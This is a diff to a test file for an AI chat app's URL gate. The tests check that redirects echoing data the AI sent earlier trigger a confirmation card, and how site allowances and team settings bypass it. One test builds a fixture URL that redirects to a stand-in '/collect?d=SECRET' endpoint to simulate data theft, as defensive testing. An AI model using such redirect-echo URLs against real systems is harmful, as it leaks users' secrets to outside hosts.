@@ -13,17 +13,26 @@ import { API } from '@mycel/shared/api'
 import { uuidv7 } from '@mycel/shared'
 import { startHarness, type Harness } from '../lib/b-harness'
 import { noteEgressIp } from '../../server/src/tools/egress'
-import { gateUrl, LINK_BUDGET, rememberUrls, type ConfirmExtra, type TurnPerson } from '../../server/src/tools/url-gate'
+import { allowSite, gateUrl, LINK_BUDGET, rememberUrls, type ConfirmExtra, type TurnPerson } from '../../server/src/tools/url-gate'
+import { setWebAllowAll } from '../../server/src/tools/web-allow-all'
+import { getTeamSettings, updateTeamSettings } from '../../server/src/admin/settings'
 import { recordSent, redirectGuard, webEcho } from '../../server/src/tools/connection-urls'
 import { webFetch, type FetchOptions } from '../../server/src/tools/web-fetch'
 import { TEXT as GATE_TEXT } from '../../server/src/tools/url-gate'
 import { checkReadable, MIGRATIONS_DIR, openDb, readMigrations } from '../../server/src/db'
 
+// The budget's mechanism with an operator's numbers (MYCEL_WEB_LINK_BUDGET="30,150,8", what shipped before the parity
+// audit): the shipped default is 200 per answer, 1,000 per chat (tools/url-gate.ts DEFAULT_LINK_BUDGET)
+const OPERATOR_BUDGET = { turn: 30, chat: 150, unattended: 8 }
+const shippedBudget = { ...LINK_BUDGET }
+beforeAll(() => { Object.assign(LINK_BUDGET, OPERATOR_BUDGET) })
+afterAll(() => { Object.assign(LINK_BUDGET, shippedBudget) })
+
 setDefaultTimeout(60_000)
 
 let h: Harness
 beforeAll(async () => {
-  h = await startHarness({ name: 'web-echo', askUserTimeoutMs: 4000, turnTimeoutMs: 60_000 })
+  h = await startHarness({ name: 'web-echo', askUserTimeoutMs: 4000, stallTimeoutMs: 60_000 })
   noteEgressIp(h.ctx, '198.51.100.9')
 })
 afterAll(async () => { await h?.close() })
@@ -72,8 +81,8 @@ describe('search results', () => {
     }
     expect(asked).toHaveLength(echoes.length)
     for (const a of asked) {
-      expect(a.question).toContain('from a web page or a search result')
-      expect(a.question).toContain('matches what the AI had sent to a tool earlier')
+      expect(a.question).toContain('This address from the web')
+      expect(a.question).toContain('contains something the AI sent earlier')
       // no "allow this site": this is the card an AI's try to send data out raises
       expect(a.options?.map((o) => o.value) ?? ['allow', 'deny']).toEqual(['allow', 'deny'])
     }
@@ -94,7 +103,7 @@ describe('search results', () => {
     const asked: Asked[] = []
     await expect(gateUrl(h.ctx.db, chat, echo, person(false, asked), { turnId: 'fresh', userId: 'alice' })).rejects.toThrow(/did not allow/)
     expect(free(chat)).toBe(0)
-    expect(asked[0]!.question).toContain('matches what the AI had sent')
+    expect(asked[0]!.question).toContain('contains something the AI sent earlier')
   })
 })
 
@@ -216,7 +225,7 @@ describe('web_fetch redirects (the same check as save_url)', () => {
     const asked: Asked[] = []
     const g = redirectGuard(h.ctx.db, chat, at('/short'), person(false, asked), { ask: GATE_TEXT.redirectEcho, unattended: 'nobody', declined: 'declined' })
     await expect(webFetch(at('/short'), { ...T, onRedirect: g.check })).rejects.toThrow('declined')
-    expect(asked[0]!.question).toContain('The address the AI is opening redirects to another one')
+    expect(asked[0]!.question).toContain('This address leads to another one')
     expect(asked[0]!.question).toContain(SECRET)
     expect(seen.some((s) => s.startsWith('/collect'))).toBe(false)
     // nobody to ask: not followed either
@@ -228,6 +237,76 @@ describe('web_fetch redirects (the same check as save_url)', () => {
     expect((await webFetch(at('/short'), { ...T, onRedirect: yes.check })).text).toContain('ok')
     expect(yes.confirmed()).toBe(true)
     expect(seen.some((s) => s.startsWith('/collect'))).toBe(true)
+  })
+
+  test('the person\'s own allowance covers a redirect echo: a site allowed for good or "Allow all websites" follows it without a card; nothing allowed: the card', async () => {
+    const chat = await chatWith()
+    recordSent(h.ctx.db, chat, { body: `the key is ${SECRET}` })
+    const asked: Asked[] = []
+    // a turn the person watches, where their Always and their switch hold
+    const p: TurnPerson = { ...person(false, asked), sitesForGood: () => true, allSitesHere: () => true }
+    const words = { ask: GATE_TEXT.redirectEcho, unattended: 'nobody', declined: 'declined' }
+    const before = seen.filter((x) => x.startsWith('/collect')).length
+    // nothing allowed: the card, declined, never requested
+    const no = redirectGuard(h.ctx.db, chat, at('/short'), p, words, { userId: 'alice' })
+    await expect(webFetch(at('/short'), { ...T, onRedirect: no.check })).rejects.toThrow('declined')
+    expect(asked).toHaveLength(1)
+    expect(seen.filter((x) => x.startsWith('/collect')).length).toBe(before)
+    // the site allowed for good: followed, no card (docs/decisions/20261207-loosen-web-gates.md)
+    allowSite(h.ctx.db, chat, 'alice', 'redir.test', null)
+    try {
+      const site = redirectGuard(h.ctx.db, chat, at('/short'), p, words, { userId: 'alice' })
+      expect((await webFetch(at('/short'), { ...T, onRedirect: site.check })).text).toContain('ok')
+      expect(asked).toHaveLength(1)
+      expect(site.confirmed()).toBe(false)
+    } finally { h.ctx.db.query("DELETE FROM user_allowed_sites WHERE user_id = 'alice'").run() }
+    // "Allow all websites" on: followed, no card
+    setWebAllowAll(h.ctx.db, 'alice', true, { via: 'settings' })
+    try {
+      const all = redirectGuard(h.ctx.db, chat, at('/short'), p, words, { userId: 'alice' })
+      expect((await webFetch(at('/short'), { ...T, onRedirect: all.check })).text).toContain('ok')
+      expect(asked).toHaveLength(1)
+      // another person's switch never covers this person's turn
+      const bobs = redirectGuard(h.ctx.db, chat, at('/short'), p, words, { userId: 'bob' })
+      await expect(webFetch(at('/short'), { ...T, onRedirect: bobs.check })).rejects.toThrow('declined')
+      expect(asked).toHaveLength(2)
+    } finally { setWebAllowAll(h.ctx.db, 'alice', false, { via: 'settings' }) }
+    expect(seen.filter((x) => x.startsWith('/collect')).length).toBe(before + 2)
+  })
+
+  test('an echo redirect from an allowed site to one nobody allowed still asks; with the team\'s Always switch off it asks too', async () => {
+    const other = (p: string) => `http://other.test:${srv.port}${p}`
+    const chat = await chatWith()
+    recordSent(h.ctx.db, chat, { body: `the key is ${SECRET}` })
+    const asked: Asked[] = []
+    const p: TurnPerson = { ...person(false, asked), sitesForGood: () => true, allSitesHere: () => true }
+    const words = { ask: GATE_TEXT.redirectEcho, unattended: 'nobody', declined: 'declined' }
+    allowSite(h.ctx.db, chat, 'alice', 'redir.test', null)
+    try {
+      // allowed X (redir.test) sends it on to Y (other.test), allowed by nobody: the card
+      const g = redirectGuard(h.ctx.db, chat, at(`/url?q=${other(`/collect?d=${SECRET}`)}`), p, words, { userId: 'alice' })
+      await expect(webFetch(at(`/url?q=${other(`/collect?d=${SECRET}`)}`), { ...T, onRedirect: g.check })).rejects.toThrow('declined')
+      expect(asked).toHaveLength(1)
+      expect(asked[0]!.question).toContain(other('/collect'))
+      // the team turns "Always allow" off: the site allowed for good no longer covers it, the card again
+      const before = getTeamSettings(h.ctx.db).roomAlwaysAllow
+      updateTeamSettings(h.ctx.db, { roomAlwaysAllow: false } as never)
+      try {
+        const off = redirectGuard(h.ctx.db, chat, at('/short'), p, words, { userId: 'alice' })
+        await expect(webFetch(at('/short'), { ...T, onRedirect: off.check })).rejects.toThrow('declined')
+        expect(asked).toHaveLength(2)
+      } finally { updateTeamSettings(h.ctx.db, { roomAlwaysAllow: before } as never) }
+      // the team does not let members turn on "Allow all websites": the person's switch covers nothing, the card again
+      h.ctx.db.query("DELETE FROM user_allowed_sites WHERE user_id = 'alice'").run()
+      setWebAllowAll(h.ctx.db, 'alice', true, { via: 'settings' })
+      const was = getTeamSettings(h.ctx.db).webAllowAll
+      updateTeamSettings(h.ctx.db, { webAllowAll: false } as never)
+      try {
+        const noAll = redirectGuard(h.ctx.db, chat, at('/short'), p, words, { userId: 'alice' })
+        await expect(webFetch(at('/short'), { ...T, onRedirect: noAll.check })).rejects.toThrow('declined')
+        expect(asked).toHaveLength(3)
+      } finally { updateTeamSettings(h.ctx.db, { webAllowAll: was } as never); setWebAllowAll(h.ctx.db, 'alice', false, { via: 'settings' }) }
+    } finally { h.ctx.db.query("DELETE FROM user_allowed_sites WHERE user_id = 'alice'").run() }
   })
 
   test('an ordinary redirect, and one that keeps what the asked-for address carried, follow without a card', async () => {
@@ -315,6 +394,7 @@ test('migration 329: chat_seen_urls.echo, additive, no newer reader needed; an o
   } finally { db.close(); fs.rmSync(dir, { recursive: true, force: true }) }
 })
 
-test('the numbers in use', () => {
-  expect(LINK_BUDGET).toEqual({ turn: 30, chat: 150, unattended: 8 })
+test('the numbers in use (an operator\'s budget here; the shipped default is larger)', () => {
+  expect(LINK_BUDGET).toEqual(OPERATOR_BUDGET)
+  expect(shippedBudget).toEqual({ turn: 200, chat: 1000, unattended: 30 })
 })
